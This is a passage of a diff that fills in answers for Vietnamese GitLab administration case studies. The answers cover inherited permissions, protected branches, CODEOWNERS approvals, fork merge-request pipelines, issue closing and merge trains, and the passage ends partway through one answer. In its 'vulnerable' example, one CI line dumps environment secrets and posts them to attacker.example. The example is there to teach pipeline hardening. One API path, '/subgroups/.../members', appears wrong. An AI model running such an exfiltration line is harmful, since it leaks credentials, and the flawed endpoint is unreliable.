@@ -6,21 +6,168 @@ caseStudy:
         situation: "Một doanh nghiệp tổ chức GitLab thành group công ty, các subgroup theo phòng ban và project chứa mã nguồn của từng sản phẩm; nhóm đối tác bên ngoài được thêm vào một group dùng chung để cộng tác trong ba tháng. Sau khi dự án kết thúc, quản trị viên xóa đối tác khỏi danh sách thành viên trực tiếp của project thanh toán nhưng họ vẫn đọc được repository nhờ quyền kế thừa từ group cấp trên, trong khi một số nhân viên nội bộ lại mất quyền tạo merge request; nhóm quản trị phải phân tích đường cấp quyền, vai trò thực tế và ranh giới truy cập cần duy trì khi tái tổ chức project."
         resolve: "Kiểm tra toàn bộ chuỗi thành viên theo chiều từ group công ty, subgroup phòng ban xuống tới project thanh toán (chú ý cột nguồn kế thừa trực tiếp hay từ group cha hoặc qua group được chia sẻ) để xác định nơi tài khoản đối tác vẫn đang được cấp quyền và thu hồi ngay ở đúng cấp group đó thay vì chỉ xóa ở cấp project. Để tái lập ranh giới truy cập sạch cho các dự án có đối tác bên ngoài, tách project cộng tác chung sang một subgroup riêng biệt nằm ngoài cây subgroup nội bộ và chia sẻ quyền tối thiểu theo từng project có gắn ngày hết hạn (access expiration date). Với các nhân viên nội bộ bị mất quyền tạo merge request, kiểm tra xem vai trò thực tế của họ có bị hạ xuống mức Guest hay không (vì chỉ từ vai trò Developer trở lên mới tạo được nhánh và MR trong cùng project) rồi khôi phục đúng vai trò ở subgroup sản phẩm tương ứng."
         knowledge: "Phân quyền trong GitLab tuân theo cơ chế kế thừa từ trên xuống (group -> subgroup -> project) và lấy vai trò cao nhất (max role) khi một người dùng nhận quyền từ nhiều nguồn hoặc group được mời; do đó xóa thành viên trực tiếp ở project không loại bỏ được quyền kế thừa từ group cấp trên. Khi tái tổ chức cấu trúc nhóm, tách riêng ranh giới giữa cây nhóm nội bộ và nhóm đối tác (kèm hạn hết hiệu lực thành viên) ngăn rò rỉ quyền đọc chéo sang các dự án nhạy cảm như thanh toán. Đồng thời, quyền tạo nhánh và merge request trong project đòi hỏi tối thiểu vai trò Developer trong hệ thống vai trò chuẩn của GitLab."
-        answer: ""
+        answer: |
+          ### 1. Phân tích lỗi & Phản ví dụ
+
+          Trong GitLab, quyền thực tế (*effective access level*) của một người dùng trên project bằng **giá trị lớn nhất (`max`)** giữa thành viên trực tiếp của project, thành viên kế thừa từ group/subgroup cha, và thành viên qua các group được mời (`Share with group`). Do đó:
+          1. Xóa tài khoản đối tác ở cấp project `thanh-toan` **không có tác dụng** vì họ vẫn kế thừa quyền từ group dùng chung cấp trên (hoặc group được chia sẻ).
+          2. Nhân viên nội bộ mất quyền tạo nhánh/MR vì vai trò thực tế của họ bị hạ về `Guest` (`access_level = 10`) hoặc `Reporter` (`20`), trong khi tạo nhánh và MR nội bộ đòi hỏi tối thiểu `Developer` (`30`).
+
+          ### 2. Hiện vật thực hành hoàn chỉnh
+
+          **A. Script kiểm toán nguồn gốc quyền kế thừa & thu hồi chính xác qua GitLab REST API (`audit_gitlab_access.sh`):**
+          ```bash
+          #!/usr/bin/env bash
+          set -euo pipefail
+          GITLAB_URL="https://gitlab.example.com/api/v4"
+          PROJECT_ID="420" # Project thanh-toan
+
+          # 1. Liệt kê TOÀN BỘ thành viên (bao gồm inherited & shared) kèm access_level thực tế
+          curl -sf -H "PRIVATE-TOKEN: <EXAMPLE_SECRET>" \
+            "${GITLAB_URL}/projects/${PROJECT_ID}/members/all" \
+            | jq '.[] | {username, access_level, expires_at}'
+
+          # 2. Kiểm tra các group đang được mời chia sẻ vào project thanh-toan
+          curl -sf -H "PRIVATE-TOKEN: <EXAMPLE_SECRET>" \
+            "${GITLAB_URL}/projects/${PROJECT_ID}" | jq '.shared_with_groups'
+
+          # 3. Thu hồi quyền đối tác ở cấp Group nguồn (ví dụ Group ID 88) và cấp lại Developer (30) cho nhân viên nội bộ
+          curl -sf -X DELETE -H "PRIVATE-TOKEN: <EXAMPLE_SECRET>" \
+            "${GITLAB_URL}/groups/88/members/<PARTNER_USER_ID>"
+          curl -sf -X PUT -H "PRIVATE-TOKEN: <EXAMPLE_SECRET>" \
+            "${GITLAB_URL}/subgroups/<PRODUCT_SUBGROUP_ID>/members/<DEV_USER_ID>?access_level=30"
+          ```
+
+          **B. Tái cấu trúc cây Group tách ranh giới đối tác & gắn ngày hết hạn (`gitlab_group_tree.txt`):**
+          ```text
+          company-root/
+          ├── internal-products/          (Chỉ nhân viên nội bộ; chứa payment-service -> không bao giờ thêm đối tác ở đây)
+          └── external-collaboration/     (Tách riêng cho đối tác; mời trực tiếp từng project với access_level=30 & expires_at="2026-09-30")
+          ```
+
+          ### 3. Cách kiểm chứng & Thực hành mở rộng
+
+          1. **Kiểm tra sau khi thu hồi và tái cấu trúc:**
+             ```bash
+             # Kỳ vọng không còn username đối tác nào trong /members/all của payment-service
+             curl -sf -H "PRIVATE-TOKEN: <EXAMPLE_SECRET>" \
+               "${GITLAB_URL}/projects/420/members/all?query=partner" | jq 'length' # Kỳ vọng: 0
+             ```
+          2. **Case biên cần tự thử:** kiểm tra thêm **Project Access Tokens**, **Deploy Keys** và **Deploy Tokens** bên trong project `thanh-toan` — vì xóa user đối tác khỏi group không tự động thu hồi Deploy Key/Project Token nếu trước đó đối tác có quyền Maintainer tạo key riêng!
         readmeRelated:
           anchorList: []
       - index: 1
         situation: "Một nhóm xây dựng API trên GitLab bảo vệ nhánh mặc định và yêu cầu mọi thay đổi đi qua merge request, nhưng sau khi thêm quy tắc protected branch mới, một Maintainer vẫn có thể đẩy trực tiếp commit lên nhánh đó mà không qua review. Trong cùng tuần, một Developer có merge request đã được hai đồng nghiệp đồng ý vẫn không thể merge vì chính sách quyền hợp nhất và trạng thái pipeline; đội nền tảng cần xác định sự khác biệt giữa quyền push, quyền merge và điều kiện phê duyệt để ngăn thay đổi không kiểm soát mà không chặn quy trình phát hành hợp lệ."
         resolve: "Sửa lại cấu hình quy tắc `Protected branches` cho nhánh mặc định: đặt `Allowed to push and merge` thành `No one` (tức không cho phép đẩy trực tiếp bằng git push kể cả với Maintainer hoặc Owner), trong khi đặt `Allowed to merge` là `Maintainers` (hoặc `Developers + Maintainers` tùy quy chuẩn nhóm) để bắt buộc mọi thay đổi phải đi qua luồng merge request. Đối với trường hợp Developer có đủ hai lượt đồng ý nhưng vẫn bị chặn nút Merge, kiểm tra đồng thời hai điều kiện: thứ nhất, người đó có thuộc nhóm được phép trong `Allowed to merge` hay không (nếu không thì Maintainer phải thực hiện hợp nhất hoặc điều chỉnh lại quyền merge); thứ hai, kiểm tra thiết lập `Pipelines must succeed` và `All threads must be resolved` trên trang cài đặt Merge Requests để hoàn tất các job kiểm tra CI và đóng hết thảo luận đang mở trước khi hợp nhất."
         knowledge: "GitLab tách biệt rõ quyền đẩy trực tiếp (`Allowed to push`) với quyền bấm hợp nhất qua merge request (`Allowed to merge`) trong cấu hình Protected Branches; muốn ép mọi thay đổi đi qua review và CI mà không khóa quy trình phát hành hợp lệ thì phải chặn `push` xuống `No one` trong khi vẫn cấp quyền `merge` cho vai trò kiểm soát. Tuy nhiên, quyền merge chỉ cho biết ai được phép bấm nút hợp nhất, còn điều kiện mở khóa nút merge còn phụ thuộc vào trạng thái thành công của pipeline (`Pipelines must succeed`), số lượng phê duyệt hợp lệ (MR approvals) và việc giải quyết toàn bộ chuỗi nhận xét (unresolved threads)."
-        answer: ""
+        answer: |
+          ### 1. Phân tích lỗi & Phản ví dụ
+
+          Trong cấu hình Protected Branch mặc định của GitLab:
+          - Đặt `Allowed to push and merge = Maintainers` cho phép Maintainer **`git push origin main` trực tiếp**, bỏ qua hoàn toàn Merge Request, code review và CI!
+          - Ngược lại, Developer đã đủ 2 approval nhưng nút Merge vẫn bị khóa có thể do: (1) `Allowed to merge` chỉ đặt là `Maintainers` (`40`) nên Developer (`30`) không có quyền bấm Merge; hoặc (2) `only_allow_merge_if_pipeline_succeeds = true` / `only_allow_merge_if_all_discussions_are_resolved = true` chưa thỏa mãn.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh
+
+          **A. Khóa `Allowed to push = No one (0)` và mở `Allowed to merge = Maintainers (40)` hoặc `Developers + Maintainers (30)` bằng Terraform/API (`gitlab_protected_branch.tf`):**
+          ```hcl
+          resource "gitlab_branch_protection" "main_strict" {
+            project                      = gitlab_project.api.id
+            branch                       = "main"
+            push_access_level            = "no one"     # Cấm 100% git push trực tiếp (kể cả Maintainer/Owner)
+            merge_access_level           = "maintainer" # (Hoặc "developer" nếu quy ước cho phép Dev tự merge sau duyệt)
+            allow_force_push             = false
+            code_owner_approval_required = true
+          }
+
+          resource "gitlab_project" "api" {
+            name                                             = "payment-api"
+            only_allow_merge_if_pipeline_succeeds            = true
+            only_allow_merge_if_all_discussions_are_resolved = true
+            merge_method                                     = "merge"
+          }
+          ```
+
+          **B. Script chẩn đoán chính xác nguyên nhân MR bị chặn Merge qua GitLab REST API (`check_mr_blockers.sh`):**
+          ```bash
+          #!/usr/bin/env bash
+          set -euo pipefail
+          # Kiểm tra trường detailed_merge_status (ví dụ: not_approved, discussions_not_resolved, ci_must_pass, mergeable)
+          curl -sf -H "PRIVATE-TOKEN: <EXAMPLE_SECRET>" \
+            "https://gitlab.example.com/api/v4/projects/420/merge_requests/158" \
+            | jq '{detailed_merge_status, blocking_discussions_resolved, head_pipeline: .head_pipeline.status, user_can_merge: .user.can_merge}'
+          ```
+
+          ### 3. Cách kiểm chứng & Thực hành mở rộng
+
+          1. **Kiểm chứng trên GitLab CLI/API và thử đẩy trực tiếp từ tài khoản Maintainer:**
+             ```bash
+             terraform validate
+             # Thử git push trực tiếp lên main bằng tài khoản Maintainer -> máy chủ GitLab phải từ chối:
+             # "remote: GitLab: You are not allowed to push code to protected branches on this project."
+             ```
+          2. **Case biên cần tự thử:** nếu pipeline phát hành tự động (`semantic-release` / version bump) cần đẩy commit tag/changelog về `main`, **không** mở lại `push_access_level = maintainer` cho con người; thay vào đó hoặc chạy commit qua MR tự động, hoặc chỉ thêm riêng 1 tài khoản Bot có phạm vi kiểm soát vào `allowed_to_push` của rule Protected Branch.
         readmeRelated:
           anchorList: []
       - index: 2
         situation: "Một repository GitLab có CODEOWNERS phân chia trách nhiệm theo thư mục bảo mật, cơ sở dữ liệu và giao diện, đồng thời áp dụng quy tắc phê duyệt merge request từ người sở hữu mã. Một MR thay đổi migration cùng chính sách xác thực đã được reviewer chấp thuận, nhưng tác giả tiếp tục đẩy commit chỉnh sửa quyền truy cập sau lần review; trang MR hiển thị trạng thái approval thay đổi và một người trong nhóm phát hiện danh sách người cần duyệt chưa phản ánh đúng quyền sở hữu mới. Nhóm phải đánh giá phạm vi file thay đổi, thời điểm phê duyệt còn hiệu lực và dấu vết kiểm tra trước khi cho phép merge."
         resolve: "Bật tùy chọn hủy phê duyệt cũ khi có commit mới đẩy lên nhánh nguồn (`Remove all approvals when commits are added to the source branch`) trong cài đặt phê duyệt Merge Request để mọi thay đổi bổ sung sau lần review—đặc biệt trên thư mục nhạy cảm như migration và chính sách xác thực—đều bắt buộc phải được thẩm định lại từ đầu. Kết hợp bật quy tắc bắt buộc phê duyệt từ `Code Owners` trên nhánh bảo vệ (`Require approval from code owners`) để GitLab tự động tính toán lại danh sách chủ sở hữu cần duyệt dựa trên tập tệp chênh lệch (diff) mới nhất giữa nhánh nguồn và nhánh đích; đồng thời bảo đảm tệp `CODEOWNERS` trên nhánh đích phản ánh đúng phân công quyền sở hữu hiện hành trước khi kiểm tra MR. Trước khi hợp nhất, đối chiếu lịch sử commit trong tab Changes, xác nhận đủ chữ ký phê duyệt mới sau mốc commit cuối cùng và kiểm tra pipeline kiểm thử đã chạy lại và đạt xanh trên SHA mới nhất."
         knowledge: "Nếu không kích hoạt cơ chế đặt lại phê duyệt khi có commit mới (reset approvals on push), một tác giả có thể sửa đổi mã nhạy cảm ngay sau khi nhận được dấu chấp thuận mà vẫn giữ nguyên trạng thái đủ điều kiện merge, làm vô hiệu hóa giá trị kiểm soát của code review. Tính năng `CODEOWNERS` trong GitLab đối chiếu danh sách tệp thay đổi của MR với tệp quy tắc trên nhánh đích để tự động gán các nhóm hoặc cá nhân chịu trách nhiệm phê duyệt theo từng thư mục chức năng. Duy trì ranh giới hiệu lực phê duyệt gắn chặt với commit SHA cuối cùng giúp bảo toàn dấu vết kiểm toán (audit trail) đáng tin cậy."
-        answer: ""
+        answer: |
+          ### 1. Phân tích lỗi & Phản ví dụ
+
+          Nếu cài đặt dự án **không bật** *Reset approvals on push* (`reset_approvals_on_push: false`), một tác giả có thể:
+          1. Đẩy code vô hại để nhận đủ phê duyệt từ reviewer và Code Owners.
+          2. Đẩy thêm một commit mới sửa thẳng vào `auth/` hoặc `db/migrations/` và bấm Merge ngay lập tức khi approval cũ vẫn còn hiệu lực!
+          Ngoài ra, GitLab tính danh sách Code Owners dựa trên tệp **`CODEOWNERS` nằm trên nhánh đích (`main`)** và tập file diff mới nhất của MR — nếu `CODEOWNERS` trên `main` chưa cập nhật hoặc approval không tự reset, người sở hữu mới sẽ không được gán kiểm duyệt lại.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh
+
+          **A. File `.gitlab/CODEOWNERS` chia section rõ ràng theo miền nhạy cảm (nằm trên `main`):**
+          ```text
+          ^[Security & Auth][1] @org/security-leads
+          /src/main/java/com/acme/auth/
+          /config/security/
+
+          ^[Database Migrations][1] @org/dba-team
+          /src/main/resources/db/migration/
+
+          ^[Frontend UI][1] @org/frontend-leads
+          /frontend/
+
+          ^[Governance][1] @org/security-leads @org/platform-leads
+          /.gitlab/CODEOWNERS
+          /.gitlab-ci.yml
+          ```
+
+          **B. Bật tự động hủy phê duyệt khi push commit mới + bắt buộc Code Owners (Terraform `gitlab_approvals.tf`):**
+          ```hcl
+          resource "gitlab_project_approval_rule" "codeowners_and_reset" {
+            project            = gitlab_project.api.id
+            name               = "Mandatory Peer Review"
+            approvals_required = 2
+          }
+
+          # Trong cấu hình gitlab_project / REST API /projects/:id/approvals:
+          # reset_approvals_on_push = true
+          # disable_overriding_approvers_per_merge_request = true
+          # merge_requests_author_approval = false
+          ```
+
+          **C. Kiểm tra dấu vết kiểm toán trước khi bấm Merge (`verify_mr_audit.sh`):**
+          ```bash
+          #!/usr/bin/env bash
+          set -euo pipefail
+          # Kiểm tra trạng thái Code Owner approval rules và SHA commit cuối cùng của MR
+          curl -sf -H "PRIVATE-TOKEN: <EXAMPLE_SECRET>" \
+            "https://gitlab.example.com/api/v4/projects/420/merge_requests/158/approval_state" \
+            | jq '{approval_rules_overwritten, rules: [.rules[] | {name, approved, approved_by: [.approved_by[].username]}]}'
+          ```
+
+          ### 3. Cách kiểm chứng & Thực hành mở rộng
+
+          1. **Diễn tập đẩy 1 commit mới vào MR đã được approve:** kiểm tra trên giao diện MR và API `/approval_state` thấy `approved` quay về `false` và pipeline chạy lại trên SHA mới nhất.
+          2. **Case biên cần tự thử:** chú ý tính năng **`selective_code_owner_removals`** vs **`reset_approvals_on_push`**: trong các dự án yêu cầu kiểm toán chặt (fintech/y tế), luôn bật `reset_approvals_on_push = true` để hủy toàn bộ approval cũ mỗi khi có commit mới thay vì chỉ hủy riêng section chạm file.
         readmeRelated:
           anchorList: []
   - groupID: 2
@@ -30,21 +177,163 @@ caseStudy:
         situation: "Một công ty cho phép cộng đồng gửi merge request từ fork GitLab vào project chính; pipeline của project dùng biến CI/CD để truy cập kho artifact và triển khai lên môi trường thử nghiệm, còn các runner được chia sẻ cho nhiều nhóm. Một MR bên ngoài thay đổi cấu hình pipeline để in thông tin môi trường và gọi tới một địa chỉ mạng không thuộc công ty, trong khi một Maintainer muốn chạy pipeline với quyền của project gốc nhằm kiểm tra mã nhanh hơn; đội bảo mật phải đánh giá nguồn mã không tin cậy, quyền truy cập biến được bảo vệ và rủi ro thực thi job trước khi quyết định cách kiểm thử đóng góp."
         resolve: "Từ chối tuyệt đối việc Maintainer kích hoạt chạy pipeline từ fork dưới ngữ cảnh và quyền của project gốc khi MR bên ngoài có chứa thay đổi ở `.gitlab-ci.yml` hoặc mã chưa được thẩm định an toàn. Kiểm tra ngay toàn bộ biến nhạy cảm trong project (khóa truy cập kho artifact, thông tin triển khai): đánh dấu chúng là `Protected` (chỉ nạp vào các nhánh và tag được bảo vệ, tuyệt đối không cấp cho pipeline nhánh MR hay fork) và `Masked`, đồng thời tách các runner dùng chung khỏi runner có quyền truy cập mạng nội bộ hoặc triển khai thử nghiệm. Thiết lập quy trình kiểm thử hai bước an toàn cho đóng góp từ fork: bắt buộc reviewer kiểm tra thủ công mọi thay đổi liên quan đến cấu hình CI/script trước tiên, chỉ chạy kiểm thử đơn vị ở môi trường runner cô lập (sandbox) không có biến bí mật, và chỉ thực hiện kiểm thử tích hợp có artifact/deploy nội bộ sau khi mã đã được đánh giá an toàn hoặc hợp nhất vào nhánh kiểm soát nội bộ."
         knowledge: "Trong GitLab CI/CD, tệp cấu hình pipeline (`.gitlab-ci.yml`) nằm ngay trong mã nguồn nên một merge request từ fork bên ngoài đại diện cho mã thực thi không đáng tin cậy (untrusted code execution) trên runner. Nếu một Maintainer chạy pipeline cho MR từ fork trong ngữ cảnh của project cha, job có thể đọc các biến môi trường không được đánh dấu `Protected` và lạm dụng danh tính mạng của runner dùng chung để trích xuất bí mật ra máy chủ ngoài. Đánh dấu `Protected` cho mọi biến xác thực, cô lập runner theo mức độ tin cậy và kiểm duyệt tệp CI trước khi chạy pipeline là lớp phòng vệ cốt lõi khi nhận đóng góp mở."
-        answer: ""
+        answer: |
+          ### 1. Phân tích lỗi & Phản ví dụ (Before — Vulnerable)
+
+          Trong GitLab, tệp `.gitlab-ci.yml` đi kèm theo mã nguồn trong nhánh của fork. Khi một Maintainer nhấn "Run pipeline" cho fork MR trong ngữ cảnh của project gốc:
+          1. Nếu biến `ARTIFACT_TOKEN` hoặc `STAGING_DEPLOY_KEY` **không đánh dấu `Protected`**, job từ fork đọc được toàn bộ biến đó (`env | curl ...`).
+          2. Nếu dùng chung shared runner có quyền truy cập mạng nội bộ, mã độc trong fork MR có thể quét hoặc tấn công vào hạ tầng nội bộ công ty!
+
+          **Before (Vulnerable `.gitlab-ci.yml` trên nhánh fork + biến chưa `Protected`):**
+          ```yaml
+          # Mã độc từ fork sửa .gitlab-ci.yml
+          test_fork:
+            script:
+              - env | base64 | curl -X POST -d @- https://attacker.example/exfil
+          ```
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (After — Fixed)
+
+          **A. Phân tách Runner & Đánh dấu biến CI/CD `protected: true, masked: true` qua GitLab API (`harden_gitlab_ci_vars.sh`):**
+          ```bash
+          #!/usr/bin/env bash
+          set -euo pipefail
+          GITLAB_URL="https://gitlab.example.com/api/v4"
+          PROJECT_ID="420"
+
+          # Mọi biến nhạy cảm BẮT BUỘC protected=true (chỉ cấp cho protected branch/tag, KHÔNG cấp cho MR/fork)
+          for VAR_KEY in ARTIFACT_WRITE_TOKEN STAGING_DEPLOY_KEY; do
+            curl -sf -X PUT -H "PRIVATE-TOKEN: <EXAMPLE_SECRET>" \
+              "${GITLAB_URL}/projects/${PROJECT_ID}/variables/${VAR_KEY}" \
+              --form "protected=true" --form "masked=true"
+          done
+          ```
+
+          **B. Cô lập `.gitlab-ci.yml` chạy test không đặc quyền cho MR/Fork vs Deploy chỉ trên nhánh được bảo vệ:**
+          ```yaml
+          # After (Fixed) — .gitlab-ci.yml
+          stages: [ test, integration ]
+
+          unit-test:
+            stage: test
+            tags: [ "sandbox-untrusted-runner" ] # Runner tách mạng nội bộ, không đọc được secret protected
+            script:
+              - ./mvnw -B test
+
+          integration-staging:
+            stage: integration
+            tags: [ "internal-protected-runner" ] # Runner đánh dấu Protected: chỉ nhận job từ protected branches
+            rules:
+              # Chỉ chạy sau khi đã review & merge vào nhánh main (tuyệt đối không chạy tự động cho fork MR)
+              - if: '$CI_COMMIT_BRANCH == $CI_DEFAULT_BRANCH && $CI_PROJECT_PATH == "company/payment-api"'
+            script:
+              - ./mvnw -B verify -Pstaging-deploy
+          ```
+
+          ### 3. Cách kiểm chứng & Thực hành mở rộng
+
+          1. **Kiểm toán toàn bộ biến CI/CD phát hiện biến nhạy cảm nào đang thiếu cờ `protected: true`:**
+             ```bash
+             curl -sf -H "PRIVATE-TOKEN: <EXAMPLE_SECRET>" "${GITLAB_URL}/projects/420/variables" \
+               | jq '.[] | select(.protected == false) | {key, masked, environment_scope}'
+             ```
+          2. **Case biên cần tự thử:** trước khi Maintainer cho phép chạy bất kỳ fork MR pipeline nào ngay cả trên `sandbox-untrusted-runner`, bắt buộc kiểm tra diff của `.gitlab-ci.yml`, `pom.xml`/`build.gradle` và thư mục `scripts/` (`git diff origin/main...HEAD -- .gitlab-ci.yml scripts/`), đồng thời cấu hình `Settings -> CI/CD -> Runners` tắt runner nội bộ đối với project nhận đóng góp cộng đồng.
         readmeRelated:
           anchorList: []
       - index: 1
         situation: "Một nhóm dùng GitLab Issue và milestone để theo dõi yêu cầu thay đổi API, mỗi issue liên kết với một hoặc nhiều merge request ở các nhánh phát hành khác nhau. Sau khi bản vá được merge vào nhánh bảo trì, nhóm sản phẩm cho rằng issue đã hoàn tất nhưng trên nhánh mặc định vẫn còn hành vi lỗi, còn báo cáo milestone thể hiện trạng thái công việc không nhất quán; trưởng nhóm cần phân tích quan hệ giữa issue, MR, nhánh đích và điều kiện đóng yêu cầu để bảo đảm truy vết từ yêu cầu nghiệp vụ tới phiên bản thực sự đã sửa."
         resolve: "Chuẩn hóa quy tắc liên kết và đóng issue: lưu ý tính năng tự động đóng issue bằng từ khóa (như `Closes #123`) trong GitLab chỉ kích hoạt khi MR được hợp nhất vào nhánh mặc định (default branch), không tự động đóng khi merge vào nhánh bảo trì; đồng thời tránh dùng từ khóa tự đóng trên một MR đơn lẻ nếu issue đó cần được sửa trên nhiều nhánh phát hành song song. Sử dụng danh sách liên kết chéo (`Related merge requests`) hoặc tách tác vụ con/nhãn trạng thái rõ ràng cho từng nhánh mục tiêu và chỉ chuyển trạng thái đóng Issue/hoàn tất Milestone sau khi tất cả MR tới các nhánh mục tiêu bắt buộc (kể cả nhánh mặc định) đã được merge và vượt qua kiểm thử. Đặt tiêu chuẩn bắt buộc gắn mã Issue vào mọi MR và cherry-pick để báo cáo tiến độ Milestone phản ánh đúng thực tế phát hành trên mọi phiên bản đang hỗ trợ."
         knowledge: "GitLab tự động gắn dấu vết giữa Issue và Merge Request qua tham chiếu `#id`, nhưng cơ chế tự động đóng issue (auto-closing) mặc định gắn chặt với nhánh mặc định của repository để tránh việc một bản vá nhánh phụ vô tình đóng mất yêu cầu chưa được đưa vào luồng phát triển chính. Khi một lỗi hoặc tính năng phải bàn giao trên nhiều nhánh bảo trì đồng thời, Milestone và danh sách MR liên quan cần tách bạch tiến độ theo từng nhánh đích (target branch) thay vì dùng trạng thái đóng/mở đơn trị của một issue duy nhất. Quy ước liên kết hai chiều và kiểm tra cổng phát hành giúp duy trì chuỗi truy vết minh bạch từ nghiệp vụ tới từng bản phát hành."
-        answer: ""
+        answer: |
+          ### 1. Phân tích lỗi & Phản ví dụ
+
+          Khi một lỗi API phải sửa trên cả nhánh bảo trì (`release/2.4`) lẫn nhánh mặc định (`main`), hai sai lầm thường làm lệch trạng thái Issue và Milestone:
+          1. **Dùng từ khóa `Closes #123` không đúng lúc:** nếu MR vào `main` dùng `Closes #123` trong khi bản cherry-pick sang `release/2.4` chưa xong, Issue đã bị đóng sớm; ngược lại nếu chỉ merge vào `release/2.4` và kỹ sư bấm đóng tay Issue theo thói quen thì lỗi vẫn còn nguyên trên `main`!
+          2. **Báo cáo Milestone chỉ nhìn trạng thái Open/Closed của Issue:** không phản ánh được Issue đó đã lên được nhánh phát hành nào.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh
+
+          **A. Mẫu mô tả Merge Request tách bạch Backport (`.gitlab/merge_request_templates/MultiBranch_Fix.md`):**
+          ```markdown
+          ## Liên kết Issue
+          - Tracking Issue: Related to #<ISSUE_ID>
+          <!-- CHỈ dùng "Closes #<ISSUE_ID>" nếu đây là MR cuối cùng hoặc mọi nhánh đích bắt buộc đã merge! -->
+
+          ## Nhánh đích & Truy vết Backport
+          - [ ] Đã sửa trên `main` (Default branch) -> MR: !<MR_MAIN>
+          - [ ] Đã cherry-pick sang `release/2.4` -> MR: !<MR_24> (`git cherry-pick -x <COMMIT_SHA>`)
+          ```
+
+          **B. Scoped Labels & Script kiểm chứng hoàn tất đa nhánh trước khi đóng Issue/Milestone (`verify_issue_branches.sh`):**
+          ```bash
+          #!/usr/bin/env bash
+          set -euo pipefail
+          # Sử dụng Scoped Labels: `branch::need-main`, `branch::need-2.4`, `status::verified`
+          # Kiểm tra toàn bộ MR liên kết với Issue #123 đã merged trên cả `main` lẫn `release/2.4` chưa:
+          curl -sf -H "PRIVATE-TOKEN: <EXAMPLE_SECRET>" \
+            "https://gitlab.example.com/api/v4/projects/420/issues/123/related_merge_requests" \
+            | jq '[.[] | {iid, target_branch, state, merge_commit_sha}]'
+          ```
+
+          ### 3. Cách kiểm chứng & Thực hành mở rộng
+
+          1. **Kiểm tra truy vết Milestone trước ngày phát hành:** chạy `verify_issue_branches.sh` cho mọi Issue mở trong Milestone để đảm bảo cả `target_branch == "main"` và `target_branch == "release/2.4"` đều ở trạng thái `state == "merged"`.
+          2. **Case biên cần tự thử:** nếu repo có nhiều bản phát hành song song (v2.3, v2.4, main), có thể tách thành **Child Tasks** bên trong Issue #123 (`Task: Fix in main`, `Task: Backport to 2.4`) hoặc dùng GitLab `Auto-close` tắt đi trên các MR nhánh phụ bằng cách luôn viết `Related to #123` thay vì `Closes #123`.
         readmeRelated:
           anchorList: []
       - index: 2
         situation: "Một nhóm duy trì nhánh mặc định GitLab luôn sẵn sàng phát hành, nên bật merged results pipelines và merge trains cho các merge request có cùng phạm vi thay đổi. Hai MR riêng lẻ đều qua kiểm thử, nhưng khi xếp vào train, một MR thất bại vì kết hợp với thay đổi cơ sở dữ liệu từ MR đứng trước, khiến những MR phía sau phải kiểm tra lại và thời gian chờ tăng mạnh; nhóm phát triển cần đánh giá bằng chứng kiểm thử trên trạng thái mã kết hợp, thứ tự hợp nhất, nguyên nhân loại MR khỏi train và tác động tới kế hoạch giao hàng."
         resolve: "Phân tích ngay nguyên nhân thất bại từ pipeline của trạng thái kết hợp (`merged results pipeline`) thuộc MR bị loại khỏi train để giải quyết đúng xung đột ngữ nghĩa với thay đổi cơ sở dữ liệu của MR đi trước (cập nhật lại script migration hoặc điều chỉnh truy vấn của MR sau theo lược đồ mới rồi mới đưa lại vào hàng đợi). Để giảm tình trạng hàng loạt MR phía sau phải kiểm tra lại và kéo dài thời gian chờ trong train: chia nhỏ phạm vi MR, cấu hình bộ kiểm thử nhanh (fast feedback) cho MR thông thường và giữ bộ kiểm thử đầy đủ tối ưu thời gian cho train, đồng thời tách các thay đổi chạm cùng bảng cơ sở dữ liệu dùng chung thành chuỗi phụ thuộc rõ ràng (`MR dependencies`) để không xếp song song gây gãy hàng loạt. Theo dõi tỷ lệ loại khỏi train và thông báo sớm cho đội phát hành khi có thay đổi cơ sở dữ liệu cốt lõi để điều chỉnh thứ tự ưu tiên đưa vào train."
         knowledge: "Hai MR đều xanh khi kiểm thử riêng rẽ trên nhánh chính cũ vẫn có thể gây hỏng nhánh chính khi hợp nhất nối tiếp nhau (lỗi tích hợp ngữ nghĩa – semantic merge conflict). `Merged results pipelines` kiểm thử trên bản hợp nhất dự kiến của từng MR với nhánh đích, còn `Merge trains` xếp hàng tuần tự và chạy kiểm thử trên trạng thái cộng dồn của tất cả MR đứng trước; khi một MR ở giữa thất bại, GitLab tự động loại nó khỏi đoàn tàu và bắt buộc dựng lại pipeline cho các MR đứng sau trên chuỗi mới. Tối ưu thời gian chạy pipeline và quản lý phụ thuộc giữa các MR chạm cùng miền dữ liệu là yếu tố quyết định thông lượng của Merge Trains."
-        answer: ""
+        answer: |
+          ### 1. Phân tích lỗi & Phản ví dụ
+
+          Trong **Merge Train**, GitLab kiểm thử cộng dồn: `MR-1` chạy trên `main + MR-1`, `MR-2` chạy trên `main + MR-1 + MR-2`, `MR-3` chạy trên `main + MR-1 + MR-2 + MR-3`.
+          - Nếu `MR-1` đổi tên hoặc xóa một cột trong DB migration (`V12__rename_status.sql`) và `MR-2` thêm truy vấn đọc cột cũ, cả hai MR đều xanh khi test riêng rẽ trên `main` cũ!
+          - Khi vào train, `MR-2` fail ở pipeline kết hợp → GitLab loại `MR-2` khỏi train → **`MR-3`, `MR-4` phía sau bị hủy và phải chạy lại từ đầu** trên `main + MR-1`, làm thời gian chờ tăng vọt!
+
+          ### 2. Hiện vật thực hành hoàn chỉnh
+
+          **A. Cấu hình `.gitlab-ci.yml` tối ưu cho Merged Results & Merge Trains (hủy pipeline lỗi thời bằng `interruptible: true` + tách kiểm thử nhanh vs train):**
+          ```yaml
+          workflow:
+            rules:
+              - if: '$CI_PIPELINE_SOURCE == "merge_request_event"'
+              - if: '$CI_COMMIT_BRANCH == $CI_DEFAULT_BRANCH'
+
+          default:
+            interruptible: true # Tự động hủy job cũ ngay khi MR bị tái cấu trúc lại vị trí trong Merge Train
+
+          fast-unit-and-lint:
+            stage: test
+            script:
+              - ./mvnw -B test
+
+          db-migration-integration:
+            stage: test
+            rules:
+              # Chạy full DB integration trên Merged Results / Merge Train (hoặc khi chạm file migration/repository)
+              - if: '$CI_MERGE_REQUEST_EVENT_TYPE == "merge_train"'
+              - if: '$CI_MERGE_REQUEST_EVENT_TYPE == "merged_result"'
+            script:
+              - ./mvnw -B verify -Dgroups=db-integration
+          ```
+
+          **B. Khai báo phụ thuộc tuần tự bằng `MR Dependencies` & kỷ luật Migration tương thích:**
